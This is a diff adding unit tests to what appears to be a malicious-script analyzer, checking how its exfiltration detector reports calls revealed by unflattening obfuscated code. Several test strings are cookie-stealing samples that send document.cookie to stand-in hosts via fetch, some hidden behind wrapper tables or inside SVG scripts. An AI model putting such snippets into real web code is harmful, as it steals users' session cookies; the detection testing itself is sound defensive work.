@@ -148,6 +148,70 @@ test('decoded layers contribute indicators from their original and rewritten cod
   assert.deepEqual(formatted.layers[0].origins, layer.origins);
 });
 
+test('unflattening adds newly revealed exfiltration evidence without repeating a visible call', () => {
+  const visible = `fetch('https://one.example.test/report', { body: document.cookie })`;
+  const source = `${visible};
+    const table = { abcde: function(f, u, p) { return f(u, p); }, fghij: 'POST' };
+    table.abcde(fetch, 'https://two.example.test/report', { method: table.fghij, body: document.cookie + suffix });`;
+  const report = analyze(source);
+  const findings = report.findings.filter(({ id }) => id === 'data-exfiltration');
+  assert.equal(findings.length, 1);
+  const occurrences = findings[0].evidence.occurrences;
+  assert.deepEqual(occurrences.map(({ detail }) => detail), [
+    'cookies → https://one.example.test/report (fetch)', 'cookies → https://two.example.test/report (fetch)',
+  ]);
+  assert.equal(source.slice(occurrences[0].start, occurrences[0].end), visible);
+  assert.equal(occurrences[1].approximate, true);
+  assert.match(occurrences[1].snippet, /^fetch\('https:\/\/two\.example\.test\/report'/);
+});
+
+test('identical exfiltration calls revealed at different sites remain separate occurrences', () => {
+  const source = `const table = { abcde: function(f, u, p) { return f(u, p); } };
+    table.abcde(fetch, 'https://one.example.test/report', { body: document.cookie });
+    table.abcde(fetch, 'https://one.example.test/report', { body: document.cookie });
+    fetch('https://one.example.test/report', { body: document.cookie });`;
+  const report = analyze(source);
+  const { occurrences } = report.findings.find(({ id }) => id === 'data-exfiltration').evidence;
+  assert.equal(occurrences.length, 3);
+  assert.equal(occurrences[0].line, 4);
+  assert.ok(occurrences.slice(1).every(({ approximate }) => approximate));
+  assert.notEqual(occurrences[1].site.start, occurrences[2].site.start);
+});
+
+test('a destination resolved during unflattening updates the original exfiltration occurrence', () => {
+  const visible = `fetch(table.abcde('https://one.example.test', '/report'), { body: document.cookie })`;
+  const body = `fetch('https://one.example.test/report', { body: table.abcde(document.cookie, suffix) })`;
+  for (const [call, statement] of [[visible, visible], [visible, `table.fghij(tap, ${visible})`], [body, `table.fghij(tap, ${body})`]]) {
+    const source = `const table = { abcde: function(a, b) { return a + b; }, fghij: function(f, v) { return f(v); } };
+      ${statement};`;
+    const { occurrences } = analyze(source).findings.find(({ id }) => id === 'data-exfiltration').evidence;
+    assert.equal(occurrences.length, 1, statement);
+    assert.equal(occurrences[0].detail, 'cookies → https://one.example.test/report (fetch)');
+    assert.equal(source.slice(occurrences[0].start, occurrences[0].end), call);
+  }
+});
+
+test('alternate SVG script readings do not repeat exfiltration revealed by unflattening', () => {
+  const source = `<svg><script>
+    const label = "&amp;";
+    const table = { abcde: function(f, u, p) { return f(u, p); } };
+    table.abcde(fetch, 'https://one.example.test/report', { body: document.cookie });
+  </script></svg>`;
+  const { occurrences } = analyze(source).findings.find(({ id }) => id === 'data-exfiltration').evidence;
+  assert.equal(occurrences.length, 1);
+  assert.equal(occurrences[0].detail, 'cookies → https://one.example.test/report (fetch)');
+  assert.equal(occurrences[0].approximate, true);
+});
+
+test('rewriting a wrapper does not double its calls to the same destination', () => {
+  const url = 'https://one.example.test/report';
+  const calls = ['first', 'second'].map((suffix) => `fetch('${url}', { body: table.fghij(document.cookie, ${suffix}) })`);
+  const source = `const table = { abcde: function(f, v) { return f(v); }, fghij: function(a, b) { return a + b; } };
+    table.abcde(tap, [${calls.join(', ')}]);`;
+  const { occurrences } = analyze(source).findings.find(({ id }) => id === 'data-exfiltration').evidence;
+  assert.deepEqual(occurrences.map(({ start, end }) => source.slice(start, end)), calls);
+});
+
 test('approximate origins distinguish multiple calls in one extracted or rewritten script', () => {
   const handler = `<button onclick="eval(&quot;console.info(1)&quot;);eval(&quot;console.info(1)&quot;)">Run</button>`;
   const wrapper = 'var t = { abcde: function(f, x) { return f(x); } }; ' +
